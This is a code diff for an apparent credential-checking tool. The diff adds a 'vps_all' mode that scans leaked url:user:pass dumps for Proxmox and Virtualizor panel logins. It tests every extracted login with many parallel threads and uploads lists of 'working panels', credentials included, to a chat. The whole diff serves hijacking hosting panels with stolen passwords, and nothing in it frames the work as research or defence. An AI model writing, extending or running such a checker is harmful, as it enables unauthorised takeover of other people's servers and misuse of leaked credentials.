@@ -2260,7 +2260,7 @@ def finish(task, stage, **extra):
         if CHAT:
             try:
                 tot_elapsed = ft(time.time() - (PB[2] or time.time()))
-                is_vps = task.get("kind") in ("vps_promox", "vps_check")
+                is_vps = task.get("kind") in ("vps_promox", "vps_check", "vps_all")
                 is_batch = task.get("kind") == "batch"
                 if is_batch:
                     mode = task.get("mode") or "-"
@@ -2369,26 +2369,57 @@ VPS_TUNE   = 64          # reachability threads (all vCPUs)
 VPS_CHECKS = 50          # login-check threads
 VPS_RETRY  = 2           # extra attempts for network errors
 
+def scan_targets(path, tag):
+    """The files a panel scan has to read.
+
+    A plain file is scanned as it is; a zip archive is unpacked under
+    WORK/<tag> and every inner file is scanned instead. The tag keeps the
+    two panel kinds apart so a combined scan unpacks the archive only once."""
+    with open(path, "rb") as fh:
+        magic = fh.read(4)
+    if magic != b"PK\x03\x04":
+        return [str(path)]
+    exd = WORK / tag
+    try:
+        shutil.rmtree(exd, ignore_errors=True)
+        exd.mkdir(parents=True)
+        with zipfile.ZipFile(path) as z:
+            z.extractall(exd)
+        return [os.path.join(root, fn)
+                for root, _d, fns in os.walk(str(exd)) for fn in sorted(fns)]
+    except Exception:
+        return [str(path)]
+
+
+def vps_parse_line(line):
+    """Return (url, user, pass) for one proxmox line, or None.
+
+    Same shape as virtl_parse_line, but the proxmox lines carry their own
+    regex: the port is not part of the match, the panel port is checked by
+    the caller."""
+    m = VPS_LINE.search(line)
+    if not m:
+        return None
+    key = (m.group(1).strip(), m.group(2).strip(), m.group(3).strip())
+    if not key[0] or not key[1]:
+        return None
+    return key
+
+
 def vps_hits(path):
     """ripgrep-style panel scan — the file is STREAMED line by line, so a 3.9 GB
     dump is scanned with a few MB of RAM (loading it whole OOM-kills the runner).
     Zip archives are unpacked and every inner file is scanned the same way."""
-    with open(path, "rb") as fh:
-        magic = fh.read(4)
-    files = [str(path)]
-    if magic == b"PK\x03\x04":
-        exd = WORK / "vpsun"
-        try:
-            shutil.rmtree(exd, ignore_errors=True)
-            exd.mkdir(parents=True)
-            with zipfile.ZipFile(path) as z:
-                z.extractall(exd)
-            files = [os.path.join(root, fn)
-                     for root, _d, fns in os.walk(str(exd)) for fn in sorted(fns)]
-        except Exception:
-            files = [str(path)]
+    return _panel_hits(scan_targets(path, "vpsun"), VPS_PANL, vps_parse_line)
+
+
+def _panel_hits(files, port, parse, msg="filtering the panel lines (streamed)…"):
+    """Stream one set of files and collect every panel line for one port.
+
+    Shared by the proxmox and the virtualizer scan so both read the file the
+    same way: line by line, never whole."""
     seen, hits = set(), []
-    anchor = VPS_PANL.encode()
+    anchor = port.encode()
     for fp in files:
         try:
             fh = open(fp, "rb")
@@ -2399,16 +2430,15 @@ def vps_hits(path):
             for raw in fh:
                 n += 1
                 if n % 5_000_000 == 0:
-                    tick("scan", 96, msg="filtering the panel lines (streamed)…",
-                         scanned=n, found=len(hits))
+                    tick("scan", 96, msg=msg, scanned=n, found=len(hits))
                 if anchor not in raw:
                     continue
                 line = raw.decode("utf-8", "ignore")
-                m = VPS_LINE.search(line)
-                if not m:
+                got = parse(line)
+                if not got:
                     continue
-                key = (m.group(1).strip(), m.group(2).strip(), m.group(3).strip())
-                if key in seen or not key[0] or not key[1]:
+                key = tuple(got)
+                if key in seen:
                     continue
                 seen.add(key)
                 hits.append(key)
@@ -2531,22 +2561,19 @@ def virtl_hits(path):
     """Streamed panel scan — the file is read line by line, so a 3.9 GB dump is
     scanned with a few MB of RAM. Zip archives are unpacked and every inner file
     is scanned the same way."""
-    with open(path, "rb") as fh:
-        magic = fh.read(4)
-    files = [str(path)]
-    if magic == b"PK\x03\x04":
-        exd = WORK / "virtlun"
-        try:
-            shutil.rmtree(exd, ignore_errors=True)
-            exd.mkdir(parents=True)
-            with zipfile.ZipFile(path) as z:
-                z.extractall(exd)
-            files = [os.path.join(root, fn)
-                     for root, _d, fns in os.walk(str(exd)) for fn in sorted(fns)]
-        except Exception:
-            files = [str(path)]
-    seen, hits = set(), []
-    anchor = VIRTL_PANL.encode()
+    return _panel_hits(scan_targets(path, "virtlun"), VIRTL_PANL, virtl_parse_line,
+                       "filtering the virtualizer lines (streamed)…")
+
+
+def vps_all_hits(path):
+    """Both panel kinds out of one dump, in a single streamed pass.
+
+    /vps_all scans for Proxmox and Virtualizer panels at the same time, so the
+    dump is read once instead of twice and the archive is unpacked once."""
+    files = scan_targets(path, "vpsallun")
+    seen_p, seen_v = set(), set()
+    proxmox, virtl = [], []
+    anchor_p, anchor_v = VPS_PANL.encode(), VIRTL_PANL.encode()
     for fp in files:
         try:
             fh = open(fp, "rb")
@@ -2557,20 +2584,21 @@ def virtl_hits(path):
             for raw in fh:
                 n += 1
                 if n % 5_000_000 == 0:
-                    tick("scan", 96, msg="filtering the virtualizer lines (streamed)…",
-                         scanned=n, found=len(hits))
-                if anchor not in raw:
-                    continue
-                line = raw.decode("utf-8", "ignore")
-                got = virtl_parse_line(line)
-                if not got:
-                    continue
-                key = (got[0], got[1], got[2])
-                if key in seen:
-                    continue
-                seen.add(key)
-                hits.append(key)
-    return hits
+                    tick("scan", 96, msg="filtering the panel lines (streamed)…",
+                         scanned=n, found=len(proxmox) + len(virtl))
+                if anchor_p in raw or anchor_v in raw:
+                    line = raw.decode("utf-8", "ignore")
+                    if anchor_p in raw:
+                        got = vps_parse_line(line)
+                        if got and got not in seen_p:
+                            seen_p.add(got)
+                            proxmox.append(got)
+                    if anchor_v in raw:
+                        got = virtl_parse_line(line)
+                        if got and got not in seen_v:
+                            seen_v.add(got)
+                            virtl.append(got)
+    return proxmox, virtl
 
 
 def virtl_base_url(url):
@@ -2986,6 +3014,98 @@ def process_vps(task):
                working=len(ok))
         return
 
+    if kind == "vps_all":
+        if task.get("url"):
+            arc = download(task["url"])
+            if arc is None:
+                finish(task, "error", err=_state.get("err") or "download failed")
+                return
+            path = str(arc)
+        elif task.get("file_id"):
+            path = tg_pull(task["file_id"], str(WORK / "vps_all_src.dat"))
+        else:
+            finish(task, "error", err="no source — send an ulp link or a file"); return
+        st("scan", 96, msg="filtering the panel lines (streamed)…", file=Path(path).name)
+        proxmox_hits, virtl_hits = vps_all_hits(path)
+        if not proxmox_hits and not virtl_hits:
+            finish(task, "error", err="no panel url:user:pass lines in the source")
+            return
+
+        # Both panel kinds are probed from the same download. The proxmox
+        # probe looks for a Proxmox UI, the virtualizer probe for a
+        # Virtualizor API, so each kind keeps its own prober.
+        total = len(proxmox_hits) + len(virtl_hits)
+        st("vps_probe", 2, total=total, ok=0, invalid=0, dead=0)
+        p_ok, p_inval, p_dead = [], [], []
+        v_ok, v_inval, v_dead = [], [], []
+        done = [0]
+        def _probe(kindname, e):
+            res = vps_probe(e) if kindname == "proxmox" else virtl_probe(e)
+            done[0] += 1
+            if kindname == "proxmox":
+                (p_ok if res[0] == "ok" else p_inval if res[0] == "invalid" else p_dead).append((e, res[1]))
+            else:
+                (v_ok if res[0] == "ok" else v_inval if res[0] == "invalid" else v_dead).append((e, res[1]))
+            tick("vps_probe", _vps_pct(done[0], total),
+                 total=total, ok=len(p_ok) + len(v_ok),
+                 invalid=len(p_inval) + len(v_inval), dead=len(p_dead) + len(v_dead),
+                 threads=VPS_TUNE,
+                 speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
+                 eta=ft((time.time() - t0) / max(1, done[0]) * (total - done[0])),
+                 elapsed=ft(time.time() - t0))
+        with ThreadPoolExecutor(max_workers=VPS_TUNE) as ex:
+            list(ex.map(lambda t: _probe(t[0], t[1]),
+                        [("proxmox", e) for e in proxmox_hits] +
+                        [("virtl", e) for e in virtl_hits]))
+        if stop():
+            finish(task, "cancelled"); return
+
+        rf = OUT / "vps_all_results.txt"
+        with open(rf, "w", encoding="utf-8", errors="ignore") as fh:
+            fh.write("=== VPS ALL — SUMMARY ===\n"
+                     "Proxmox extracted     : %d\n"
+                     "Proxmox reachable     : %d\n"
+                     "Proxmox not proxmox   : %d\n"
+                     "Proxmox dead          : %d\n"
+                     "Virtualizer extracted : %d\n"
+                     "Virtualizer reachable : %d\n"
+                     "Virtualizer not virtl : %d\n"
+                     "Virtualizer dead      : %d\n"
+                     "Date                  : %s\n\n"
+                     "=== PROXMOX REACHABLE ===\n%s\n"
+                     "=== PROXMOX NOT PROXMOX ===\n%s\n"
+                     "=== PROXMOX DEAD / UNREACHABLE ===\n%s\n\n"
+                     "=== VIRTUALIZER REACHABLE ===\n%s\n"
+                     "=== VIRTUALIZER NOT VIRTUALIZER ===\n%s\n"
+                     "=== VIRTUALIZER DEAD / UNREACHABLE ===\n%s\n" % (
+                         len(proxmox_hits), len(p_ok), len(p_inval), len(p_dead),
+                         len(virtl_hits), len(v_ok), len(v_inval), len(v_dead),
+                         time.strftime("%Y-%m-%d %H:%M:%S"),
+                         "".join("%s:%s:%s\n" % e for (e, _n) in p_ok),
+                         "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n)
+                                 for (e, n) in p_inval),
+                         "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n)
+                                 for (e, n) in p_dead),
+                         "".join("%s:%s:%s\n" % e for (e, _n) in v_ok),
+                         "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n)
+                                 for (e, n) in v_inval),
+                         "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n)
+                                 for (e, n) in v_dead)))
+        st("vps_pack", 99, total=total, ok=len(p_ok) + len(v_ok))
+        sent = upload(str(rf),
+                      "🖥🧪 VPS ALL — Proxmox %s/%s · Virtualizer %s/%s reachable"
+                      % (len(p_ok), len(proxmox_hits), len(v_ok), len(virtl_hits)))
+        pw = write_working(str(OUT / "vps_all_proxmox_working.txt"),
+                           [e for (e, _n) in p_ok], "VPS ALL — PROXMOX")
+        vw = write_working(str(OUT / "vps_all_virtl_working.txt"),
+                           [e for (e, _n) in v_ok], "VPS ALL — VIRTUALIZER")
+        sent2 = upload(pw, "✅ VPS ALL — %s working Proxmox panels" % len(p_ok)) if pw else 0
+        sent3 = upload(vw, "✅ VPS ALL — %s working Virtualizer panels" % len(v_ok)) if vw else 0
+        finish(task, "done", total=total, reach=len(p_ok) + len(v_ok),
+               invalid=len(p_inval) + len(v_inval), unreach=len(p_dead) + len(v_dead),
+               sent=1 if sent else 0, working=len(p_ok) + len(v_ok))
+        return
+
     if kind == "vps_verify":
         if task.get("url"):
             arc = download(task["url"])
@@ -3331,6 +3451,123 @@ def batch_panels(task, paths, virtl=False, total_bytes=0):
            files=len(paths), bytes=total_bytes, mode=task.get("mode"))
 
 
+def _batch_hits_all(paths):
+    """Both panel kinds out of every file of the batch.
+
+    Each file is read once and both kinds are collected from it, so a batch
+    never downloads or unpacks a file twice."""
+    proxmox, virtl = [], []
+    seen_p, seen_v = set(), set()
+    for p in paths:
+        p_hits, v_hits = vps_all_hits(p)
+        for e in p_hits:
+            if e in seen_p:
+                continue
+            seen_p.add(e)
+            proxmox.append((os.path.basename(p), e))
+        for e in v_hits:
+            if e in seen_v:
+                continue
+            seen_v.add(e)
+            virtl.append((os.path.basename(p), e))
+    return proxmox, virtl
+
+
+def batch_panels_all(task, paths, total_bytes=0):
+    """Scan every file of the batch for both panel kinds and probe them all."""
+    t0 = time.time()
+
+    st("scan", 72, msg="filtering the panel lines (streamed)…",
+       files_total=len(paths))
+    proxmox, virtl = _batch_hits_all(paths)
+    if not proxmox and not virtl:
+        finish(task, "error",
+               err="no proxmox or virtualizer panel url:user:pass lines in the batch")
+        return
+
+    total = len(proxmox) + len(virtl)
+    st("vps_probe", 74, total=total, ok=0, invalid=0, dead=0)
+    p_ok, p_inval, p_dead = [], [], []
+    v_ok, v_inval, v_dead = [], [], []
+    done = [0]
+
+    def _probe(item):
+        kindname, src_file, e = item
+        res = vps_probe(e) if kindname == "proxmox" else virtl_probe(e)
+        done[0] += 1
+        if kindname == "proxmox":
+            (p_ok if res[0] == "ok" else p_inval if res[0] == "invalid" else p_dead).append((src_file, e, res[1]))
+        else:
+            (v_ok if res[0] == "ok" else v_inval if res[0] == "invalid" else v_dead).append((src_file, e, res[1]))
+        tick("vps_probe", 74 + done[0] * 24 // max(1, total),
+             total=total, ok=len(p_ok) + len(v_ok),
+             invalid=len(p_inval) + len(v_inval), dead=len(p_dead) + len(v_dead),
+             threads=BATCH_SCAN_WORKERS,
+             speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
+             eta=ft((time.time() - t0) / max(1, done[0]) * (total - done[0])),
+             elapsed=ft(time.time() - t0))
+
+    with ThreadPoolExecutor(max_workers=BATCH_SCAN_WORKERS) as ex:
+        list(ex.map(_probe,
+                    [("proxmox", src, e) for (src, e) in proxmox] +
+                    [("virtl", src, e) for (src, e) in virtl]))
+    if stop():
+        finish(task, "cancelled")
+        return
+
+    rf = OUT / "vps_all_results.txt"
+    with open(rf, "w", encoding="utf-8", errors="ignore") as fh:
+        fh.write("=== VPS ALL — BATCH SUMMARY ===\n"
+                 "Files              : %d\n"
+                 "Proxmox extracted   : %d\n"
+                 "Proxmox reachable   : %d\n"
+                 "Proxmox not proxmox : %d\n"
+                 "Proxmox dead        : %d\n"
+                 "Virtualizer extracted : %d\n"
+                 "Virtualizer reachable : %d\n"
+                 "Virtualizer not virtl : %d\n"
+                 "Virtualizer dead      : %d\n"
+                 "Date                : %s\n\n"
+                 "=== PROXMOX REACHABLE ===\n%s\n"
+                 "=== PROXMOX NOT PROXMOX ===\n%s\n"
+                 "=== PROXMOX DEAD / UNREACHABLE ===\n%s\n\n"
+                 "=== VIRTUALIZER REACHABLE ===\n%s\n"
+                 "=== VIRTUALIZER NOT VIRTUALIZER ===\n%s\n"
+                 "=== VIRTUALIZER DEAD / UNREACHABLE ===\n%s\n" % (
+                     len(paths), len(proxmox), len(p_ok), len(p_inval), len(p_dead),
+                     len(virtl), len(v_ok), len(v_inval), len(v_dead),
+                     time.strftime("%Y-%m-%d %H:%M:%S"),
+                     "".join("%s:%s:%s  [%s]\n" % (e[0], e[1], e[2], src)
+                             for (src, e, _n) in p_ok),
+                     "".join("%s:%s:%s  (%s)  [%s]\n" % (e[0], e[1], e[2], n, src)
+                             for (src, e, n) in p_inval),
+                     "".join("%s:%s:%s  (%s)  [%s]\n" % (e[0], e[1], e[2], n, src)
+                             for (src, e, n) in p_dead),
+                     "".join("%s:%s:%s  [%s]\n" % (e[0], e[1], e[2], src)
+                             for (src, e, _n) in v_ok),
+                     "".join("%s:%s:%s  (%s)  [%s]\n" % (e[0], e[1], e[2], n, src)
+                             for (src, e, n) in v_inval),
+                     "".join("%s:%s:%s  (%s)  [%s]\n" % (e[0], e[1], e[2], n, src)
+                             for (src, e, n) in v_dead)))
+
+    st("vps_pack", 99, total=total, ok=len(p_ok) + len(v_ok))
+    sent = upload(str(rf),
+                  "🖥🧪 VPS ALL — Proxmox %s/%s · Virtualizer %s/%s reachable"
+                  % (len(p_ok), len(proxmox), len(v_ok), len(virtl)))
+    pf = write_working(str(OUT / "vps_all_proxmox_working.txt"),
+                       [e for (_src, e, _n) in p_ok], "VPS ALL — PROXMOX")
+    vf = write_working(str(OUT / "vps_all_virtl_working.txt"),
+                       [e for (_src, e, _n) in v_ok], "VPS ALL — VIRTUALIZER")
+    if pf:
+        upload(pf, "✅ VPS ALL — %s working Proxmox panels" % len(p_ok))
+    if vf:
+        upload(vf, "✅ VPS ALL — %s working Virtualizer panels" % len(v_ok))
+    finish(task, "done", total=total, reach=len(p_ok) + len(v_ok),
+           invalid=len(p_inval) + len(v_inval), unreach=len(p_dead) + len(v_dead),
+           sent=1 if sent else 0, files=len(paths), bytes=total_bytes,
+           mode=task.get("mode"))
+
+
 def batch_extract(task, paths, total_bytes=0):
     """Extract every archive of the batch, then search the whole set at once."""
     passwords = task.get("passwords") or []
@@ -3451,6 +3688,8 @@ def process_batch(task):
         batch_panels(task, paths, virtl=False, total_bytes=total_bytes)
     elif mode == "vps_virtl":
         batch_panels(task, paths, virtl=True, total_bytes=total_bytes)
+    elif mode == "vps_all":
+        batch_panels_all(task, paths, total_bytes=total_bytes)
     elif mode == "extract":
         batch_extract(task, paths, total_bytes=total_bytes)
     else:
@@ -3673,7 +3912,7 @@ def main():
     task = dict(_TASK_) if _TASK_ else {}
     if task.get("url") and task.get("fallback_url"):
         task["url"] = prefer_direct(task.get("url"), task.get("fallback_url"))
-    if task.get("kind") in ("vps_promox", "vps_check", "vps_virtl", "vps_verify"):
+    if task.get("kind") in ("vps_promox", "vps_check", "vps_virtl", "vps_verify", "vps_all"):
         process_vps(task)
         return
     if task.get("kind") == "batch":
